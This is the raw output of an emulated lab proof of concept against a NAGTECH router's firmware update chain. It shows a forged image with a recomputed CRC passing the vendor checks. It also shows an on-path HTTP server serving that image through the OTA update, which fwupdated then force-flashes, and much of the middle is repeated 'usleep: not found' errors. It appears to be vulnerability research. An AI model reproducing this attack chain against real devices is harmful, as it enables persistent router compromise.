@@ -1,0 +1,395 @@
+=== B03-16 lab runner ===
+readiness: board_name=bo-rt622-g31 ubus objects: cpe-tools cpe-tools.autoupdate cpe-tools.health cpe-tools.license cpe-tools.lpdet cpe-tools.mesh cpe-tools.passwd cpe-tools.rgb_led cpe-tools.watchdog cpe-tools.wireless dhcp dnsmasq file fwupdate iwinfo log network network.device network.interface network.interface.lan network.interface.loopback network.interface.wan network.interface.wan6 network.interface.wan_zcip network.wireless service session system uci umdns 
+{
+	"kernel": "6.1.0-50-arm64",
+	"hostname": "BO-RT622-G31",
+	"model": "BO-RT622-G31",
+	"board_name": "bo-rt622-g31",
+	"release": {
+		"distribution": "NAGTECH",
+		"version": "3.3.3",
+		"revision": "3.3.3-2512081045-1dcd4b66d5",
+		"codename": "easywrt",
+		"target": "mediatek/mt7981",
+		"description": "3.3.3-2512081045-1dcd4b66d5",
+		"builddate": "20251208"
+	}
+}
+fwupdate methods:
+'fwupdate' @33a1f59e
+	"check":{}
+	"update":{"force":"String","partition":"String","timeout":"Integer","attempts":"Integer","delay":"Integer"}
+	"test":{"file":"String","partition":"String"}
+	"state":{}
+### lab cmd 1  [uptime 82.50]
+=== B03-16 emulation PoC: vendor userland DISTRIB_ID='NAGTECH'DISTRIB_RELEASE='3.3.3'DISTRIB_REVISION='3.3.3-2512081045-1dcd4b66d5'DISTRIB_CODENAME='easywrt'DISTRIB_TARGET='mediatek/mt7981'DISTRIB_ARCH='aarch64_cortex-a53'DISTRIB_DESCRIPTION='3.3.3-2512081045-1dcd4b66d5'DISTRIB_TAINTS='no-all glibc busybox'DISTRIB_BUILDDATE='20251208' ===
+--- fwupdate ubus object
+'fwupdate' @33a1f59e"check":{}"update":{"force":"String","partition":"String","timeout":"Integer","attempts":"Integer","delay":"Integer"}"test":{"file":"String","partition":"String"}"state":{}
+--- md5 of vendor update-chain files
+ec294f56d0441ffdbab2f278537f185c  /sbin/fwupdated
+7e4962db0b0179b389c7228219b73492  /sbin/sysupgrade
+61fa894bcbc865a562fe402f507328f7  /usr/bin/fwtool
+9d19174c109da7b558b24badeb473dc7  /lib/upgrade/platform.sh
+b81bbc61305c24808a979a55d459a9c7  /lib/upgrade/fwtool.sh
+--- LAB STEP: QEMU virt has no NAND. Load the Debian MTD core and bind a static partition table over /proc/mtd (read by fwupdated for its size check)
+insmod mtd.ko rc=0
+mount --bind /tmp/mtd.txt /proc/mtd rc=0
+7f2596561b32bd197242be0056edd183  /tmp/orig.bin
+d4c8d584e60173602b11001633686475  /tmp/tampered.bin
+1a5d3157ee7c3d850601d0cc93ce55da  /tmp/garbage.bin
+4d3abd4fd98d85a78b5ce24351278f62  /tmp/nometa.bin
+--- [A] ORIGINAL vendor image: ubus call fwupdate test
+{"error_code": "0","error_message": "No Error","check_code": "0","check_message": "No Error"}
+--- [B] FORGED image (attacker squashfs + attacker-recomputed CRC32, vendor metadata block unchanged)
+{"error_code": "0","error_message": "No Error","check_code": "0","check_message": "No Error"}
+--- [B] sysupgrade -T /tmp/tampered.bin   (the pre-check the web UI runs before flashing, system_firmware.lua:30)
+sysupgrade -T exit=0
+--- [C] 65536 random bytes
+{"error_code": "3","error_message": "Error on checking firmware","check_code": "-5","check_message": "No Error"}
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=5
+--- [C] same file with -F (what fwupdated's OTA path passes)
+No Error
+Image check 'platform_check_image' failed but --force given - will update anyway!
+sysupgrade -F -T exit=0
+--- [D] vendor image with the fwtool metadata block stripped
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=5
+--- [E] OTA check: default URL is http://update.snr.systems/update.xml (uci override unset); /etc/hosts pins the name to the on-path lab server
+uci fwupdate_xml_url rc=1 (non-zero = unset)
+http://update.snr.systems/update.xml
+{"version": "","buildtime": "","releasenotes": "","force": "","need_update": "","error_code": "1","error_message": "Error on checking update avialability"}
+--- [H] OTA UPDATE: ubus call fwupdate update (payload fetched over plain HTTP from the on-path server)
+[t=0] fwupdate.state {"state":"XML_CONNECT","message":""}
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+{"version": "","buildtime": "","force_update": "0","error_code": "1","error_message": "Error on checking update avialability"} (update reply)
+--- OTA payload written by fwupdated:
+ls: /tmp/fwupdate.bin: No such file or directory
+md5sum: can't open '/tmp/fwupdate.bin': No such file or directory
+--- attacker image (tampered.bin) md5 for comparison:
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+d4c8d584e60173602b11001633686475  /tmp/tampered.bin
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+/tmp/lab.cmd: line 38: usleep: not found
+### lab cmd 1 exit 0
+### lab cmd 2  [uptime 167.34]
+--- [E] OTA check: default URL http://update.snr.systems/update.xml (uci override unset); /etc/hosts pins the name to the on-path lab server
+uci fwupdate_xml_url rc=1 (non-zero = unset)
+http://update.snr.systems/update.xml
+192.168.1.2 update.snr.systems
+{"version": "3.3.4-b0316poc","buildtime": "20261229","releasenotes": "B03-16 PoC: attacker-served update description","force": "1","need_update": "1","error_code": "0","error_message": "No Error"}
+--- [H] OTA UPDATE: ubus call fwupdate update (payload fetched over plain HTTP from the on-path server)
+[t=0] fwupdate.state {"state":"XML_DONE","message":""}
+[t=1] fwupdate.state {"state":"FIRMWARE_CONNECT","message":""}
+{"version": "3.3.4-b0316poc","buildtime": "20261229","force_update": "0","error_code": "0","error_message": "No Error"} (update reply)
+--- OTA payload written by fwupdated:
+-rw-r--r--    1 Admin    root      14203096 Dec 29 00:33 [0;0m/tmp/fwupdate.bin[m
+d4c8d584e60173602b11001633686475  /tmp/fwupdate.bin
+--- attacker image (tampered.bin) for comparison:
+d4c8d584e60173602b11001633686475  /tmp/tampered.bin
+[t=2] fwupdate.state {"state":"WAIT_DELAY","message":""}
+[t=2] process:  7330 Admin     3856 S    /bin/sh /sbin/sysupgrade -F /tmp/fwupdate.bin
+[t=3] fwupdate.state {"state":"NONE","message":""}
+[t=3] process:  7330 Admin     3988 S    /bin/sh /sbin/sysupgrade -F /tmp/fwupdate.bin
+[t=4] process:  7330 Admin     3988 S    /bin/sh /sbin/sysupgrade -F /tmp/fwupdate.bin
+[t=4] process:  7401 Admin     3508 R    /bin/sh /sbin/sysupgrade nand /tmp/fwupdate.bin
+[t=5] fwupdate.state 
+[t=5] process:  7401 Admin     3508 R    /bin/sh /sbin/sysupgrade nand /tmp/fwupdate.bin
